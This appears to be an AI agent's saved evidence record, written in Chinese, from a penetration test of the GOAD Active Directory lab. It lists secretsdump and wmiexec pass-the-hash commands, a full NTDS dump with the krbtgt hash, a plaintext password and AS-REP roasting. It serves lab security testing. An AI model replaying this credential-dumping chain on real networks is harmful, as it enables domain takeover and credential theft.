@@ -1,0 +1,13 @@
+# Action Call Record
+
+## Action
+
+- Name: save_evidence
+- Human Readable Thought: 
+
+## Params
+
+```json
+{"@action":"save_evidence","evidence_content":"凭据获取（2026-12-07，任务3）：\n1) 初始凭据来源：Guest 空口令登录 192.168.56.22，下载 \\\\CASTELBLACK\\all 中的 sam.hive/security.hive/system.hive，离线 secretsdump LOCAL 得到本地哈希：Administrator:500 = aad3b435b51404eeaad3b435b51404ee:dbd13e1c4e338284ac4e9874f7de6ef4、vagrant:1000 = e02bc503339d51f71d913c245d35b50b、bootKey 0xd2193fe194ed3c2248d80fd232a9e456。\n2) 远程执行验证：wmiexec.py -hashes \u003cAdministrator NTLM\u003e Administrator@192.168.56.22 执行 whoami → castelblack\\administrator，whoami /user → SID S-1-5-21-1762700894-296361930-2293049804-500（CASTELBLACK 本地管理员）。\n3) 哈希复用：同一哈希在 192.168.56.11(DC02 WINTERFELL) 通过 SMB 认证（SMBv3.0 dialect used），在 .23/.10/.12 返回 STATUS_LOGON_FAILURE(0xc000006d)。\n4) DC02 域转储：secretsdump.py -hashes \u003c同上\u003e Administrator@192.168.56.11 成功，输出：\n   - 本地 SAM：Administrator 500 同上、Guest 501、DefaultAccount 503\n   - LSA：NORTH\\WINTERFELL$ 机器账号明文口令（plain_password_hex 已捕获）、DefaultPassword = NORTH\\robb.stark:sexywolfy（明文）、DPAPI_SYSTEM、NL$KM\n   - NTDS（DRSUAPI）：krbtgt:502 = aad3b435b51404eeaad3b435b51404ee:5c3960feb7b15ea2375ac21f4e827a8d；Administrator:500 同上；vagrant 1000 e02bc503339d51f71d913c245d35b50b；arya.stark 1111 4f622f4cd4284a887228940e2ff4e709；eddard.stark 1112 d977b98c6c9282c5c478be1d97b237b8；catelyn.stark 1113 cba36eccfd9d949c73bc73715364aff5；robb.stark 1114 831486ac7f26860c9e2f51ac91e1a07a；sansa.stark 1115 b777555c2e2e3716e075cc255b26c14d；brandon.stark 1116 84bbaa1c58b7f69d2192560a3f932129；rickon.stark 1117 7978dc8a66d8e480d9a86041f8409560；hodor 1118 337d2667505c203904bd899c6c95525e；jon.snow 1119 b8d76e56e9dac90539aff05e3ccb1755；samwell.tarly 1120 f5db9e027ef824d029262068ac826843；jeor.mormont 1121 6dccf1c567c56a40e56691a723a49664；sql_svc 1122 84a5092f53390ea48d660be52b93b804；WINTERFELL$ 1001 4e753ce34315c7a9c429bf3076e94d7e；CASTELBLACK$ 1106 ec6db6533f9e2ce31fa0cb68429f4079；SEVENKINGDOMS$ 1105 32e04e6c70f95d198026aca918d03217；另含各账号 AES256/AES128/DES Kerberos 密钥。\n5) 域凭据验证：NORTH\\robb.stark:sexywolfy 通过 LDAP NTLM 绑定 192.168.56.11（who_am_i = NORTH\\robb.stark），并成功 SMB 登录 192.168.56.22（共享 ADMIN$/all/C$/IPC$/public）；该账号 LDAP 可读 19 个用户对象、2 台计算机（WINTERFELL、CASTELBLACK）、trustedDomain 条目（trustPartner=sevenkingdoms.local, direction=3, attributes=32）。\n6) AS-REP：brandon.stark 无预认证要求，已取得 $krb5asrep$23$brandon.stark@NORTH.SEVENKINGDOMS.LOCAL 哈希（因已直接获得 NTDS 中其 NTLM 84bbaa1c58b7f69d2192560a3f932129，破解不再必要）。\n控制含义：NORTH 域（DC02）已被完全接管，拥有 krbtgt 与全部账号哈希，可签发黄金票据、DCSync 与跨域（sevenkingdoms.local 双向信任、attrs=0x20 WITHIN_FOREST）继续推进；CASTELBLACK 本地管理员口令与 DC02 本地管理员相同，是本次横向的关键复用点。","evidence_id":"goad.cred.north_domain","identifier":"save_north_domain_compromise"}
+```
+
